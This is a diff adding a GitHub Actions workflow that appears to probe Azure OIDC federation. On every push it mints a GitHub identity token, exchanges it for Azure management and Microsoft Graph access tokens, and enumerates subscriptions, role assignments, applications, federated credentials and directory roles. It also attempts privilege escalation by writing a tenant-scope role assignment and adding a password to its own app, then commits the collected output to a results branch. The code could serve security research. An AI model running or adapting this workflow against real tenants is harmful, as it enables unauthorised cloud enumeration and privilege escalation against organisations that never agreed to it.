@@ -1,0 +1,173 @@
+name: ul-azoidc2
+on:
+  push:
+    branches: [ master, azmxt ]
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: write
+jobs:
+  azo:
+    runs-on: ubuntu-latest
+    timeout-minutes: 15
+    steps:
+      - uses: actions/checkout@v4
+      - name: mint-enumerate
+        run: |
+          set -u
+          OUT="results/azoidc2_${GITHUB_REF_NAME}_${GITHUB_RUN_ID}.txt"
+          mkdir -p results
+          {
+          echo "RUN=$GITHUB_RUN_ID REF=$GITHUB_REF REFNAME=$GITHUB_REF_NAME REPO=$GITHUB_REPOSITORY SHA=$GITHUB_SHA WORKFLOW=$GITHUB_WORKFLOW"
+          python3 - <<'PY'
+          import json,os,base64,urllib.request,urllib.parse,urllib.error,hashlib,secrets
+          def post_form(url,data,timeout=30):
+              req=urllib.request.Request(url,data=urllib.parse.urlencode(data).encode(),headers={'Content-Type':'application/x-www-form-urlencoded'},method='POST')
+              try:
+                  r=urllib.request.urlopen(req,timeout=timeout); return r.status,r.read().decode('utf-8','replace')
+              except urllib.error.HTTPError as e: return e.code,e.read().decode('utf-8','replace')
+              except Exception as e: return 0,repr(e)
+          def get(url,tok=None,timeout=30,method='GET',obj=None):
+              h={'Accept':'application/json'}
+              if tok: h['Authorization']='Bearer '+tok
+              data=None
+              if obj is not None: h['Content-Type']='application/json'; data=json.dumps(obj).encode()
+              req=urllib.request.Request(url,data=data,headers=h,method=method)
+              try:
+                  r=urllib.request.urlopen(req,timeout=timeout); return r.status,r.read().decode('utf-8','replace')
+              except urllib.error.HTTPError as e: return e.code,e.read().decode('utf-8','replace')
+              except Exception as e: return 0,repr(e)
+          def claims(t):
+              try:
+                  a=t.split('.')[1]; a+='='*(-len(a)%4)
+                  return json.loads(base64.urlsafe_b64decode(a))
+              except Exception: return {}
+          def mint(aud):
+              u=os.environ.get('ACTIONS_ID_TOKEN_REQUEST_URL',''); rt=os.environ.get('ACTIONS_ID_TOKEN_REQUEST_TOKEN','')
+              if not u: return ''
+              req=urllib.request.Request(u+'&audience='+urllib.parse.quote(aud, safe=''),headers={'Authorization':'bearer '+rt})
+              try:
+                  r=urllib.request.urlopen(req,timeout=20); return json.loads(r.read())['value']
+              except Exception as e:
+                  print('MINT_ERR',repr(e)); return ''
+          TEN='bea6c11a-f807-44d9-bb68-141b394d5bb6'; CLI='a67c74ac-4b82-419d-9388-169fb5ecbfd6'
+          def exchange(idt,scope,label):
+              st,b=post_form('https://login.microsoftonline.com/'+TEN+'/oauth2/v2.0/token',{
+                 'grant_type':'client_credentials','client_id':CLI,
+                 'client_assertion_type':'urn:ietf:params:oauth:client-assertion-type:jwt-bearer',
+                 'client_assertion':idt,'scope':scope})
+              tok=''
+              if st==200:
+                  try: tok=json.loads(b)['access_token']
+                  except Exception: pass
+              cc=claims(tok) if tok else {}
+              info={k:cc.get(k) for k in ['aud','tid','appid','oid','idtyp','roles','scp','exp']}
+              print('EXCH',label,'code',st,'toklen',len(tok),'claims',json.dumps(info)[:400])
+              if st!=200: print('EXCH',label,'body',b[:300].replace('\n',' '))
+              return tok
+          IDT=mint('api://AzureADTokenExchange')
+          print('IDT_LEN',len(IDT))
+          c=claims(IDT)
+          print('IDT_CLAIMS',json.dumps({k:c.get(k) for k in ['sub','aud','iss','repository','repository_owner','ref','event_name','job_workflow_ref','exp']})[:500])
+          # control A: one-byte-mutated assertion
+          if IDT:
+              mut=IDT[:-1]+('A' if IDT[-1]!='A' else 'B')
+              tokA=exchange(mut,'https://management.azure.com/.default','CTL_MUT_ASSERTION')
+          # control B: wrong audience
+          IDT2=mint('https://github.com/adaptnova')
+          if IDT2:
+              c2=claims(IDT2)
+              print('IDT2_AUD',c2.get('aud'))
+              tokB=exchange(IDT2,'https://management.azure.com/.default','CTL_WRONG_AUDIENCE')
+          ARM=exchange(IDT,'https://management.azure.com/.default','ARM')
+          GRA=exchange(IDT,'https://graph.microsoft.com/.default','GRAPH')
+          def aget(url,label):
+              st,b=get(url,ARM)
+              print('ARMGET',label,'code',st,'body',b[:900].replace('\n',' '))
+              return st,b
+          aget('https://management.azure.com/subscriptions?api-version=2022-12-01','subscriptions')
+          aget('https://management.azure.com/tenants?api-version=2022-12-01','tenants')
+          aget('https://management.azure.com/providers/Microsoft.Management/managementGroups?api-version=2021-04-01','managementGroups')
+          aget('https://management.azure.com/providers/Microsoft.Authorization/roleAssignments?api-version=2022-04-01&$filter=atScope()','roleAssignments_atScope')
+          aget('https://management.azure.com/providers/Microsoft.Authorization/roleDefinitions?api-version=2022-04-01','roleDefinitions')
+          aget('https://management.azure.com/providers/Microsoft.Billing/billingAccounts?api-version=2020-05-01','billingAccounts')
+          aget('https://management.azure.com/providers/Microsoft.Subscription/aliases?api-version=2021-10-01','aliases')
+          aget('https://management.azure.com/providers/Microsoft.ResourceGraph/resources?api-version=2021-03-01','resourceGraph_get_expected_405')
+          # escalation attempt: tenant-scope roleAssignment write (expect 403)
+          rid=secrets.token_hex(16)
+          rid=str(__import__('uuid').UUID(rid))
+          st,b=get('https://management.azure.com/providers/Microsoft.Authorization/roleAssignments/'+rid+'?api-version=2022-04-01',ARM,'PUT',{
+             'properties':{'roleDefinitionId':'/providers/Microsoft.Authorization/roleDefinitions/acdd72a7-3385-48ef-bd42-f606fba81ae7','principalId':'46e322d0-74f8-463b-a8e9-f75ad4e96543','principalType':'ServicePrincipal'}})
+          print('ARMPUT roleAssignment_tenant code',st,'body',b[:500].replace('\n',' '))
+          # subscriptions loop (none expected)
+          try: subs=json.loads(get('https://management.azure.com/subscriptions?api-version=2022-12-01',ARM)[1]).get('value',[])
+          except Exception: subs=[]
+          print('SUBS_COUNT',len(subs))
+          for s in subs:
+              sid=s.get('subscriptionId','')
+              for r in ['eastus2','eastus','westeurope']:
+                  st,b=get('https://management.azure.com/subscriptions/'+sid+'/providers/Microsoft.Compute/usages?api-version=2023-07-01&location='+r,ARM)
+                  print('USAGE',sid,r,'code',st,'body',b[:600].replace('\n',' '))
+              st,b=get('https://management.azure.com/subscriptions/'+sid+'/providers/Microsoft.Authorization/permissions?api-version=2022-04-01',ARM)
+              print('PERMS',sid,'code',st,'body',b[:600].replace('\n',' '))
+              st,b=get('https://management.azure.com/subscriptions/'+sid+'/providers/Microsoft.Compute/skus?api-version=2021-07-01&$filter=location%20eq%20%27eastus2%27',ARM)
+              print('SKUS',sid,'code',st,'body',b[:600].replace('\n',' '))
+          if GRA:
+              def gget(url,label):
+                  st,b=get(url,GRA); print('GRAPHGET',label,'code',st,'body',b[:800].replace('\n',' ')); return st,b
+              gget('https://graph.microsoft.com/v1.0/organization','organization')
+              st,b=gget('https://graph.microsoft.com/v1.0/applications?%24filter=appId%20eq%20%27'+CLI+'%27&%24select=id,appId,displayName,signInAudience,passwordCredentials,requiredResourceAccess','application_self')
+              appid=''
+              try: appid=(json.loads(b).get('value') or [{}])[0].get('id','')
+              except Exception: pass
+              print('APP_OBJID',appid)
+              if appid:
+                  gget('https://graph.microsoft.com/v1.0/applications/'+appid+'/owners','application_owners')
+                  gget('https://graph.microsoft.com/v1.0/applications/'+appid+'/federatedIdentityCredentials','application_fics')
+              st,b=gget('https://graph.microsoft.com/v1.0/servicePrincipals?%24filter=appId%20eq%20%27'+CLI+'%27&%24select=id,appId,displayName','servicePrincipal_self')
+              spid=''
+              try: spid=(json.loads(b).get('value') or [{}])[0].get('id','')
+              except Exception: pass
+              print('SP_OBJID',spid)
+              if spid:
+                  gget('https://graph.microsoft.com/v1.0/servicePrincipals/'+spid+'/appRoleAssignments','sp_appRoleAssignments')
+                  gget('https://graph.microsoft.com/v1.0/servicePrincipals/'+spid+'/appRoleAssignedTo','sp_appRoleAssignedTo')
+                  gget('https://graph.microsoft.com/v1.0/servicePrincipals/'+spid+'/ownedObjects','sp_ownedObjects')
+                  gget('https://graph.microsoft.com/v1.0/servicePrincipals/'+spid+'/memberOf','sp_memberOf')
+              st,b=gget('https://graph.microsoft.com/v1.0/applications?%24select=id,appId,displayName&%24top=999','applications_all')
+              try:
+                  apps=json.loads(b).get('value',[])
+              except Exception: apps=[]
+              print('APPS_TOTAL',len(apps))
+              shown=0
+              for a in apps[:60]:
+                  st2,b2=get('https://graph.microsoft.com/v1.0/applications/'+a['id']+'/federatedIdentityCredentials',GRA)
+                  n=-1
+                  try: n=len(json.loads(b2).get('value',[])) if st2==200 else -1
+                  except Exception: n=-1
+                  if st2==200:
+                      subs_list=[x.get('subject') for x in json.loads(b2).get('value',[])]
+                      print('APPFIC',a.get('appId'),str(a.get('displayName'))[:40],'fic=',n,json.dumps(subs_list)[:300])
+                      shown+=1
+                      if shown>=25: break
+                  else:
+                      print('APPFIC',a.get('appId'),'code',st2,'body',b2[:120].replace('\n',' '))
+                      break
+              # addPassword escalation attempt on self app (expect 403 without app-role perms)
+              if appid:
+                  pw='Ul'+secrets.token_urlsafe(18)
+                  st,b=get('https://graph.microsoft.com/v1.0/applications/'+appid+'/addPassword',GRA,'POST',{'passwordCredential':{'displayName':'ul-azoidc2','endDateTime':'2027-12-21T00:00:00Z'}})
+                  print('ADDPW self code',st,'body',b[:200].replace('\n',' '),'secret_present',('secretText' in b))
+              gget('https://graph.microsoft.com/v1.0/tenants','graph_tenants')
+              gget('https://graph.microsoft.com/v1.0/directoryRoles','directoryRoles')
+          print('AZOIDC2-DONE')
+          PY
+          } 2>&1 | tee "$OUT"
+          git config user.name "ul-azoidc2"
+          git config user.email "ul-azoidc2@users.noreply.github.com"
+          git add results
+          git commit -m "ul-azoidc2 results ${GITHUB_REF_NAME} ${GITHUB_RUN_ID}" >/dev/null 2>&1 || true
+          git push origin "HEAD:refs/heads/ul-azoidc2-results" >/dev/null 2>&1 || echo "PUSH_RESULTS_FAIL"
+      - name: show
+        if: always()
+        run: tail -80 results/*.txt || true
